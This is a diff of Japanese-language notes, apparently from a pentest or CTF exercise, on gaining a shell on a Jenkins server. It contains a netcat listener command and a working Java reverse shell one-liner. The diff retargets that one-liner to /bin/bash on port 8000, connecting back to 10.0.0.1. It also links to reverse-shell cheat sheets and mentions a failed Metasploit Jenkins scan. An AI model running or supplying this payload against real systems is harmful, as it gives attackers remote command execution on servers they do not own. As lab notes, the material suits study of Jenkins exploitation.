@@ -98,11 +98,13 @@ Jenkinsサーバ側で #Reverseshell スクリプトを実行して、
 $ nc -lnvp 8000
 ```
 
-[Reverse Shell Cheat Sheet](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md) 
+[Reverse Shell Cheat Sheet](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)  に色々な言語のReverse Shellがある。
+
+
 ```text
 String host="10.0.0.1";
-int port=4242;
-String cmd="cmd.exe";
+int port=8000;
+String cmd="/bin/bash";
 Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new Socket(host,port);InputStream pi=p.getInputStream(),pe=p.getErrorStream(), si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(pe.available()>0)so.write(pe.read());while(si.available()>0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);try {p.exitValue();break;}catch (Exception e){}};p.destroy();s.close();
 ```
 
@@ -113,6 +115,7 @@ https://book.hacktricks.xyz/pentesting/pentesting-web/jenkins#code-execution
 
 #jenkins を使っていることが分かっていると、
 #mfsconsole で攻撃できるらしい・・・？
+試してみたがだめだった。
 
 ```
 msf6 > use auxiliary/scanner/http/jenkins_enum 
